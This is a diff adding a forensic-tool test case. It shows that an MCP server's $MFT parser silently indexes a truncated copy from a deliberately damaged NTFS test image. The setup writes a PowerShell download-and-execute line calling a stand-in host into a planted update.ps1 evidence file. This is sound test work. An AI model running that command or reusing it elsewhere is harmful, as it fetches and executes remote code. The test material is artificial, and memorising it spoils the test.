@@ -1,0 +1,98 @@
+# Matrix case P1041-018: run_mft_parser extracts $MFT with `icat <image> 0`
+# and hands the output to MFTECmd whenever icat exits 0 with some output
+# (tools/extract/misc.py 549-563), without comparing its length with the
+# $MFT's size.
+# Evidence: an NTFS volume image made in setup with mkntfs and filled through
+# ntfs-3g (FUSE, mounted with no_def_opts as the server's user) with a user
+# profile and 60 system files; then the $DATA run of $MFT's own record is
+# shortened from 35 to 16 clusters, as damage to MFT record 0 leaves it: the
+# attribute keeps its size of 135,168 bytes while its run covers 65,536, and
+# TSK's icat then exits 0 with the first 64 records. A copy of the whole $MFT
+# is kept outside the evidence folder before the damage, for comparison.
+# icat and istat are the image's own The Sleuth Kit, MFTECmd the image's own
+# EZ Tools build.
+case_id: P1041-018
+problem: P1041
+server: mulder
+variant: mulder-3164843
+commit: 3164843baf74c7fe69e7121dbd6150f8f77ce660
+display: source-vs-result
+level: mcp
+realism: possible
+realism_ko: "디스크의 불량 섹터나 갑작스러운 전원 차단으로 MFT 레코드가 손상된 볼륨은 실제 사건에 들어온다. `$MFT` 자신의 레코드가 상하면 icat은 오류 없이 앞부분만 낸다."
+coverage: full
+fuse: true
+fixture:
+  # A tool of this PoC, not evidence: shortens the first data run of the
+  # $MFT's own record (MFT entry 0) to the given number of clusters.
+  - path: tools/mftrun.py
+    root: outside
+    text: |
+      import struct, sys
+      img, newlen = sys.argv[1], int(sys.argv[2])
+      with open(img, 'r+b') as f:
+          bs = f.read(512)
+          bps = struct.unpack_from('<H', bs, 11)[0]; spc = bs[13]
+          mft = struct.unpack_from('<Q', bs, 0x30)[0] * bps * spc
+          f.seek(mft); rec = bytearray(f.read(1024))
+          a = struct.unpack_from('<H', rec, 0x14)[0]
+          while True:
+              t, l = struct.unpack_from('<II', rec, a)
+              if t == 0xFFFFFFFF:
+                  break
+              if t == 0x80:
+                  p = a + struct.unpack_from('<H', rec, a + 0x20)[0]
+                  n = rec[p] & 0xF
+                  old = int.from_bytes(rec[p + 1:p + 1 + n], 'little')
+                  rec[p + 1:p + 1 + n] = newlen.to_bytes(n, 'little')
+                  print(f'$MFT first run: {old} -> {newlen} clusters')
+                  break
+              a += l
+          f.seek(mft); f.write(rec)
+setup:
+  - mkdir -p ${EVIDENCE}/disk ${TMP}/m && dd if=/dev/zero of=${EVIDENCE}/disk/WKS-0142-C.dd bs=1M count=32 2>/dev/null && mkntfs -F -Q -q -L OS ${EVIDENCE}/disk/WKS-0142-C.dd 2>/dev/null
+  - ntfs-3g -o rw,no_def_opts ${EVIDENCE}/disk/WKS-0142-C.dd ${TMP}/m && mkdir -p ${TMP}/m/Users/jlee/AppData/Local/Temp ${TMP}/m/Windows/System32 && printf 'IEX (New-Object Net.WebClient).DownloadString("http://198.51.100.23/a")\r\n' > ${TMP}/m/Users/jlee/AppData/Local/Temp/update.ps1 && for i in $(seq 1 60); do printf 'MZ' > ${TMP}/m/Windows/System32/drv$i.sys; done; fusermount -u ${TMP}/m
+  - icat ${EVIDENCE}/disk/WKS-0142-C.dd 0 > ${OUTSIDE}/MFT.whole && python3 ${OUTSIDE}/tools/mftrun.py ${EVIDENCE}/disk/WKS-0142-C.dd 16
+summary: >-
+  On an NTFS volume image whose $MFT record's data run is cut to 16 of its 35
+  clusters, run_mft_parser answers success and indexes MFTECmd's output of
+  the first 64 records, so a search for update.ps1 finds nothing, while
+  istat reports the $MFT's size as 135168 and MFTECmd on the whole $MFT
+  lists Users/jlee/AppData/Local/Temp/update.ps1; the response does not say
+  the copy is short.
+summary_ko: "`$MFT` 레코드의 데이터 런이 35 클러스터 중 16으로 잘린 NTFS 볼륨 이미지에서 `run_mft_parser`는 성공을 돌려주고 앞 64개 레코드에 대한 MFTECmd 출력을 적재해, `update.ps1`을 찾으면 아무것도 나오지 않는다. istat은 `$MFT` 크기를 135168로 보고하고, 온전한 `$MFT`에 MFTECmd를 돌리면 `Users/jlee/AppData/Local/Temp/update.ps1`이 나온다. 응답에는 사본이 짧다는 말이 없다."
+symptom_ko: "이 서버는 icat이 0으로 끝나면 출력을 `$MFT`로 받아 MFTECmd에 넘기고, `$MFT`의 크기와 대조하지 않는다."
+expected_ko: "꺼낸 `$MFT`의 길이를 그 속성의 크기와 대조하고, 다르면 응답에 불완전한 사본이라고 밝혀야 한다."
+impact_ko: "모델은 MFT 타임라인을 볼륨 전체의 것으로 알고, 레코드 64번 뒤에 있는 사용자 파일(`update.ps1`)이 볼륨에 없다고 판단한다."
+setup_ko: "사용자 폴더의 PowerShell 스크립트와 시스템 파일 60개가 든 NTFS 볼륨 이미지를 만들고, `$MFT` 레코드의 데이터 런을 16 클러스터로 줄인다. 사건을 만들고 `run_mft_parser`와 `search`를 부른다."
+steps:
+  - tool: scan_evidence
+    note_ko: "준비: 사건 만들기"
+    args:
+      evidence_path: ${EVIDENCE}
+      case_id: wks-0142
+  - tool: run_mft_parser
+    note_ko: "결함 호출: 이미지의 `$MFT` 파싱"
+    args:
+      image_path: ${EVIDENCE}/disk/WKS-0142-C.dd
+    timeout_s: 400
+  - tool: search
+    note_ko: "확인 호출: 사용자 폴더의 스크립트 찾기"
+    args:
+      query: update.ps1
+  - run: istat ${EVIDENCE}/disk/WKS-0142-C.dd 0 | grep 'DATA (128'; icat ${EVIDENCE}/disk/WKS-0142-C.dd 0 | wc -c; mkdir -p mft && dotnet /opt/zimmermantools/MFTECmd.dll -f ${OUTSIDE}/MFT.whole --csv mft > mft.log 2>&1; cat mft/*.csv | wc -l; grep -h 'update\.ps1' mft/*.csv | cut -d, -f1-8 | head -1
+    note_ko: "비교: `$MFT` 속성의 크기, icat이 내는 길이, 손상 전 온전한 `$MFT`의 MFTECmd 결과"
+    timeout_s: 300
+expect:
+  - step: 2
+    note_ko: "`$MFT` 파싱은 성공해 적재된다"
+    regex: '"status": "success",\s*"source": "ez\.mft"'
+  - step: 2
+    note_ko: "응답에 사본이 짧다는 말이 없다"
+    not_regex: 'truncat|short|mismatch|65536|135168'
+  - step: 3
+    note_ko: "적재된 MFT에서 `update.ps1`이 찾아지지 않는다"
+    regex: '"total_matches": 0,'
+  - step: 4
+    note_ko: "`$MFT`의 크기는 135168이고 icat은 65536바이트만 내며, 온전한 `$MFT`에는 `update.ps1`이 있다"
+    regex: 'size: 135168[\s\S]*\n65536\n[\s\S]*update\.ps1'
